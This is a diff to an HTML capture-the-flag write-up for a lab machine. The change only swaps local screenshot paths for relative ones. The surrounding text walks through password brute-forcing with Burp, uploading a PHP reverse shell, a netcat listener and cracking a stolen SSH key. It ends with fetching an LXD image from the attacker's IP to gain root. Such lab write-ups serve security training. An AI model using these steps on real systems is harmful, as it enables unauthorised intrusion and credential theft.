@@ -165,7 +165,7 @@
                         <li><code>-oN nmap_flowise.txt</code> — Save human-readable output to <code>nmap_flowise.txt</code>.</li>
                     </ul>
                 </div>
-                <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\1.png" alt="nmap scan output" class="screenshot"/>
+                <img src="Screenshots/1.png" alt="nmap scan output" class="screenshot"/>
                 <p>Key findings</p>
                 <ul>
                     <li>22/tcp open — SSH (OpenSSH 9.6p1 on Ubuntu)</li>
@@ -173,7 +173,7 @@
                     <li>Found robots.txt with 2 disallowed entries and a possible <code>/admin.php</code> and <code>/SeCR37.txt</code> entry.</li>
                 </ul>
                 <p>Robots.txt contained two disallowed paths pointing to sensitive resources.</p>
-                <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\2.png" alt="Attempt to access admin.php — access denied" class="screenshot"/>
+                <img src="Screenshots/2.png" alt="Attempt to access admin.php — access denied" class="screenshot"/>
                 <pre><code class="language-none">
 User-agent: *
 Disallow: /admin.php
@@ -181,10 +181,10 @@ Disallow: /SeCR37.txt
                 </code></pre>
 
                 <p>Attempting to open <code>/admin.php</code> directly by IP returned an access-denied message (site requires proper hostname).</p>
-                <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\3.png" alt="Attempt to access admin.php — access denied" class="screenshot"/>
+                <img src="Screenshots/3.png" alt="Attempt to access admin.php — access denied" class="screenshot"/>
 
                 <p class="small">I also retrieved <code>/SeCR37.txt</code> which contained a hostname hint:</p>
-                <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\4.png" alt="SeCR37.txt contents showing ritecms.local" class="screenshot"/>
+                <img src="Screenshots/4.png" alt="SeCR37.txt contents showing ritecms.local" class="screenshot"/>
 
 
                 <p class="small">Conclusion: the webserver uses name-based virtual hosts and expects requests for <code>ritecms.local</code>. Browsing by raw IP routes to a default vhost which denies access.</p>
@@ -204,11 +204,11 @@ echo "10.10.37.13  ritecms.local" | sudo tee -a /etc/hosts
 sudo nano /etc/hosts, then add 10.10.37.13  ritecms.local, then save.
 # then browse to: http://ritecms.local/</code></pre>
 
-                <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\5.png" alt="Browser view of the default page" class="screenshot"/>
+                <img src="Screenshots/5.png" alt="Browser view of the default page" class="screenshot"/>
                 <p>Browse to: http://ritecms.local/</p>
-                <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\6.png" alt="Browser view of the ritecms.local page" class="screenshot"/>
+                <img src="Screenshots/6.png" alt="Browser view of the ritecms.local page" class="screenshot"/>
                 <p>Revisit /admin.php — it may be accessible only when the correct Hostname is supplied.</p>
-                <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\7.png" alt="The login page for admin.php" class="screenshot"/>
+                <img src="Screenshots/7.png" alt="The login page for admin.php" class="screenshot"/>
             </details>
         </section>
 
@@ -225,7 +225,7 @@ sudo nano /etc/hosts, then add 10.10.37.13  ritecms.local, then save.
                         <li>Type any random value as the password.</li>
                         <li>Click on the Login button while Burp Suite Professional is running to intercept the request.</li>
                     </ul>
-                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\8.png" alt="Login form submission with Burp Suite interception" class="screenshot"/>
+                    <img src="Screenshots/8.png" alt="Login form submission with Burp Suite interception" class="screenshot"/>
                 </div>
 
                 <div>
@@ -234,7 +234,7 @@ sudo nano /etc/hosts, then add 10.10.37.13  ritecms.local, then save.
                         <li>In Burp’s Proxy tab, locate the captured login request.</li>
                         <li>Right-click the request and choose Send to Intruder.</li>
                     </ul>
-                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\9.png" alt="Burp Suite intercepting the login request" class="screenshot"/>
+                    <img src="Screenshots/9.png" alt="Burp Suite intercepting the login request" class="screenshot"/>
                 </div>
 
                 <div>
@@ -253,7 +253,7 @@ sudo nano /etc/hosts, then add 10.10.37.13  ritecms.local, then save.
                         <li>The total number of requests generated in the attack is the product of the number of positions and the number of payloads in the payload set.</li>
                         <li>The Sniper attack is useful for fuzzing a number of request parameters individually for common vulnerabilities.</li>
                     </ul>
-                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\10.png" alt="Burp Intruder Positions tab configuration" class="screenshot"/>
+                    <img src="Screenshots/10.png" alt="Burp Intruder Positions tab configuration" class="screenshot"/>
                 </div>
 
                 <div>
@@ -263,7 +263,7 @@ sudo nano /etc/hosts, then add 10.10.37.13  ritecms.local, then save.
                         <li>Click Load and upload the desired wordlist file containing password guesses.</li>
                         <li>Look at the lab hint: “Our community may be able to help; the admin has pinned several important resources that could assist you. <a href="http://t.me/hackfest2025">Telegram Community</a>” this may point to curated resources or wordlists relevant to the lab.</li>
                     </ul>
-                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\11.png" alt="Burp Intruder Payloads tab configuration" class="screenshot"/>
+                    <img src="Screenshots/11.png" alt="Burp Intruder Payloads tab configuration" class="screenshot"/>
                 </div>
 
 
@@ -275,7 +275,7 @@ sudo nano /etc/hosts, then add 10.10.37.13  ritecms.local, then save.
                         <li>Once the attack completes, examine the response or status codes in the results table.</li>
                         <li>Identify the request that produces a different response — this typically indicates a successful login.</li>
                     </ul>
-                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\12.png" alt="Burp Intruder attack results showing a successful response" class="screenshot"/>
+                    <img src="Screenshots/12.png" alt="Burp Intruder attack results showing a successful response" class="screenshot"/>
                 </div>
 
                 <div>
@@ -283,7 +283,7 @@ sudo nano /etc/hosts, then add 10.10.37.13  ritecms.local, then save.
                     <ul>
                         <li>Use the discovered credentials to log in to the admin panel.</li>
                     </ul>
-                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\13.png" alt="Successful login to the admin panel" class="screenshot"/>
+                    <img src="Screenshots/13.png" alt="Successful login to the admin panel" class="screenshot"/>
                 </div>
 
                 <div>
@@ -291,15 +291,15 @@ sudo nano /etc/hosts, then add 10.10.37.13  ritecms.local, then save.
                     <ul>
                         <li>After successful login, navigate to the site’s Admin area and locate the File Manager.</li>
                     </ul>
-                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\14.png" alt="Admin dashboard showing File Manager link" class="screenshot"/>
+                    <img src="Screenshots/14.png" alt="Admin dashboard showing File Manager link" class="screenshot"/>
                 </div>
 
                 <div>
                     <ul>
                         <li>The File Manager section has an Upload area.</li>
                     </ul>
-                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\15.png" alt="File Manager interface" class="screenshot"/>
-                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\19.png" alt="File Manager Upload button" class="screenshot"/>
+                    <img src="Screenshots/15.png" alt="File Manager interface" class="screenshot"/>
+                    <img src="Screenshots/19.png" alt="File Manager Upload button" class="screenshot"/>
                 </div>
 
                 <div>
@@ -311,7 +311,7 @@ sudo nano /etc/hosts, then add 10.10.37.13  ritecms.local, then save.
                     <pre><code class="language-bash">wget https://raw.githubusercontent.com/pentestmonkey/php-reverse-shell/refs/heads/master/php-reverse-shell.php -O ~kali/Flowise/php-reverse-shell.php</code></pre>
                     <h2>File Upload Vulnerability</h2>
                     <p>File upload vulnerabilities occur when a web server allows users to upload files to its filesystem without sufficiently validating their name, type, contents, or size. Failing to properly enforce restrictions can allow an attacker to upload arbitrary and potentially dangerous files, such as server-side script files that enable Remote Code Execution (RCE).</p>
-                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\16.png" alt="The php-reverse-shell file" class="screenshot"/>
+                    <img src="Screenshots/16.png" alt="The php-reverse-shell file" class="screenshot"/>
                 </div>
 
                 <div>
@@ -319,7 +319,7 @@ sudo nano /etc/hosts, then add 10.10.37.13  ritecms.local, then save.
                         <li>Then, replace the listener IP placeholder &lt;ATTACKER_IP&gt; with the attacker's listener address and save the file.</li>
                     </ul>
                     <pre><code class="language-bash">sudo nano php-reverse-shell.php</code></pre>
-                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\17.png" alt="Editing the php-reverse-shell file with attacker's IP" class="screenshot"/>
+                    <img src="Screenshots/17.png" alt="Editing the php-reverse-shell file with attacker's IP" class="screenshot"/>
                 </div>
 
                 <div>
@@ -327,7 +327,7 @@ sudo nano /etc/hosts, then add 10.10.37.13  ritecms.local, then save.
                         <li>After saving the file, a listener must be started in the attacker environment.</li>
                     </ul>
                     <pre><code class="language-bash">nc -lvnp 4444</code></pre>
-                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\18.png" alt="Netcat listener running on port 4444" class="screenshot"/>
+                    <img src="Screenshots/18.png" alt="Netcat listener running on port 4444" class="screenshot"/>
 
                     <h2>Netcat (nc)</h2>
                     <p>Netcat is a versatile networking utility used for reading from and writing to network connections using TCP or UDP. It's often used for simple network testing and establishing shells.</p>
@@ -348,14 +348,14 @@ sudo nano /etc/hosts, then add 10.10.37.13  ritecms.local, then save.
                 </ul>
                 <div>
                     <p>Return to the web application, click the upload button, and select the <code>php-reverse-shell.php</code> file. Once the upload is complete, locate the file in the interface and click on it to trigger execution.</p>
-                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\20.png" alt="Uploading the reverse shell" class="screenshot"/>
-                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\21.png" alt="Uploaded file visible in File Manager" class="screenshot"/>
-                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\22.png" alt="Clicking the reverse shell file" class="screenshot"/>
+                    <img src="Screenshots/20.png" alt="Uploading the reverse shell" class="screenshot"/>
+                    <img src="Screenshots/21.png" alt="Uploaded file visible in File Manager" class="screenshot"/>
+                    <img src="Screenshots/22.png" alt="Clicking the reverse shell file" class="screenshot"/>
                 </div>
 
                 <div>
                     <p>After clicking the file in the web application, a connection was established back to the attacker's system.</p>
-                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\23.png" alt="Successful reverse shell connection in Netcat" class="screenshot"/>
+                    <img src="Screenshots/23.png" alt="Successful reverse shell connection in Netcat" class="screenshot"/>
                     <p>The shell was presented in a non-interactive state, so an upgrade to an interactive shell was required to improve usability and command execution. After executing the Python command, Press Ctrl + Z to suspend (background) the shell job and regain control of the local terminal.</p>
                     <pre><code class="language-bash">python3 -c 'import pty; pty.spawn("/bin/bash")'</code></pre>
                     <ul>
@@ -400,7 +400,7 @@ sudo nano /etc/hosts, then add 10.10.37.13  ritecms.local, then save.
                         <li>noah: member of `noah`, `sudo`, `users`, and `henry`.</li>
                         <li>henry: member of `henry`, `adm`, `cdrom`, `sudo`, `dip`, `plugdev`, `lxd`, and `noah`.</li>
                     </ul>
-                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\24.png" alt="Group memberships output" class="screenshot"/>
+                    <img src="Screenshots/24.png" alt="Group memberships output" class="screenshot"/>
                     <p>This group configuration provides an important insight:</p>
                     <ul>
                         <li>The www-data user is part of the noah group.</li>
@@ -410,9 +410,9 @@ sudo nano /etc/hosts, then add 10.10.37.13  ritecms.local, then save.
                         <li>The presence of a readable private key file (`id_rsa`) is notable, as it indicates a potential misconfiguration of file permissions.</li>
                     </ul>
                 </div>
-                <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\25.png" alt="Viewing the contents of the id_rsa private key" class="screenshot"/>
+                <img src="Screenshots/25.png" alt="Viewing the contents of the id_rsa private key" class="screenshot"/>
                 <p>To analyze the key, its content was copied and transferred to the attacker environment, where it was saved to a new file named id_rsa.</p>
-                <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\26.png" alt="Saving the key on the attacker machine" class="screenshot"/>
+                <img src="Screenshots/26.png" alt="Saving the key on the attacker machine" class="screenshot"/>
 
                 <p>Now, we convert the private key into a hash format using ssh2john and then crack the password with John the Ripper.</p>
                 <pre><code class="language-bash">ssh2john id_rsa > hash</code></pre>
@@ -421,7 +421,7 @@ sudo nano /etc/hosts, then add 10.10.37.13  ritecms.local, then save.
                     <li><code>id_rsa</code> — The filename of the private key.</li>
                     <li><code>> hash</code> — Redirects the output to a file named hash.</li>
                 </ul>
-                <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\27.png" alt="Running ssh2john to extract the hash" class="screenshot"/>
+                <img src="Screenshots/27.png" alt="Running ssh2john to extract the hash" class="screenshot"/>
                 <p>Then use John the Ripper to crack the generated hash file.</p>
                 <pre><code class="language-bash">john hash --wordlist=wordlist.txt</code></pre>
                 <ul>
@@ -430,7 +430,7 @@ sudo nano /etc/hosts, then add 10.10.37.13  ritecms.local, then save.
                     <li><code>--wordlist=wordlist.txt</code> — Specifies the dictionary file to use for the brute-force attempt.</li>
                 </ul>
 
-                <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\28.png" alt="John the Ripper cracking the hash" class="screenshot"/>
+                <img src="Screenshots/28.png" alt="John the Ripper cracking the hash" class="screenshot"/>
                 <p>After cracking, we discovered the private key's passphrase (which belongs to henry). We then used the private key along with the cracked password to log in via SSH as henry.</p>
                 <pre><code class="language-bash">chmod 600 id_rsa</code></pre>
                 <ul>
@@ -443,8 +443,8 @@ sudo nano /etc/hosts, then add 10.10.37.13  ritecms.local, then save.
                     <li><code>henry@10.10.37.13</code> — Specifies the username (`henry`) and the target IP.</li>
                     <li><code>-i id_rsa</code> — Specifies the private key file (`id_rsa`) to use for authentication.</li>
                 </ul>
-                <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\29.png" alt="Changing permissions and SSH login command" class="screenshot"/>
-                <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\34.png" alt="Successful SSH login as henry" class="screenshot"/>
+                <img src="Screenshots/29.png" alt="Changing permissions and SSH login command" class="screenshot"/>
+                <img src="Screenshots/34.png" alt="Successful SSH login as henry" class="screenshot"/>
             </details>
         </section>
 
@@ -462,12 +462,12 @@ sudo nano /etc/hosts, then add 10.10.37.13  ritecms.local, then save.
                         <li>Users who belong to the `lxd` group can interact with the LXD daemon without needing root privileges.</li>
                         <li>This group membership gives significant control, as container management can be abused to gain root access on the host.</li>
                     </ul>
-                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\30.png" alt="Henry's group membership list showing lxd" class="screenshot"/>
+                    <img src="Screenshots/30.png" alt="Henry's group membership list showing lxd" class="screenshot"/>
                 </div>
 
                 <div>
                     <p>We will use the lxd-alpine-builder repository on GitHub, a utility for creating Alpine Linux images compatible with LXD for exploitation purposes.</p>
-                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\31.png" alt="GitHub repository for lxd-alpine-builder" class="screenshot"/>
+                    <img src="Screenshots/31.png" alt="GitHub repository for lxd-alpine-builder" class="screenshot"/>
                     <p>We proceed by cloning the repository on our attacker machine, allowing us to review and use the files locally.</p>
                     <pre><code class="language-bash">git clone https://github.com/saghul/lxd-alpine-builder.git</code></pre>
                     <p>Clones the remote Git repository.</p>
@@ -480,7 +480,7 @@ sudo nano /etc/hosts, then add 10.10.37.13  ritecms.local, then save.
                     </ul>
 
                     <div>
-                        <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\32.png" alt="Output of the build-alpine script" class="screenshot"/>
+                        <img src="Screenshots/32.png" alt="Output of the build-alpine script" class="screenshot"/>
                         <p>After the build script finishes generating the image, we remove any previously existing files to ensure a clean environment.</p>
                         <p>Next, we start a simple Python-based web server in the current directory so that the generated image can be served over the network to the victim machine.</p>
                         <pre><code class="language-bash">rm alpine-v3.13-x86_64-20210218_0139.tar.gz</code></pre>
@@ -488,14 +488,14 @@ sudo nano /etc/hosts, then add 10.10.37.13  ritecms.local, then save.
                         <ul>
                             <li><code>python3 -m http.server</code> — Starts a basic HTTP server, serving files from the current directory on port 8000 (by default).</li>
                         </ul>
-                        <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\33.png" alt="Python HTTP server running" class="screenshot"/>
+                        <img src="Screenshots/33.png" alt="Python HTTP server running" class="screenshot"/>
                         <p>Back in Henry’s SSH connection, we move to the <code>/tmp</code> directory and use wget to retrieve the image from the attacker machine.</p>
                         <pre><code class="language-bash">cd /tmp</code></pre>
                         <pre><code class="language-bash">wget http://10.9.252.175:8000/alpine-v3.22-x86_64-20251108_1059.tar.gz</code></pre>
                         <ul>
                             <li>This command downloads the LXD image from the attacker machine's IP address (`10.9.252.175`) on port 8000.</li>
                         </ul>
-                        <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\35.png" alt="Wget downloading the LXD image on the victim machine" class="screenshot"/>
+                        <img src="Screenshots/35.png" alt="Wget downloading the LXD image on the victim machine" class="screenshot"/>
                     </div>
                 </div>
                 <div>
@@ -527,7 +527,7 @@ sudo nano /etc/hosts, then add 10.10.37.13  ritecms.local, then save.
                     <p>To get the root flag:</p>
                     <pre><code class="language-bash">cat root_flag.txt</code></pre>
 
-                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\36.png" alt="Successful root access and finding the flag" class="screenshot"/>
+                    <img src="Screenshots/36.png" alt="Successful root access and finding the flag" class="screenshot"/>
 
                 </div>
             </details>
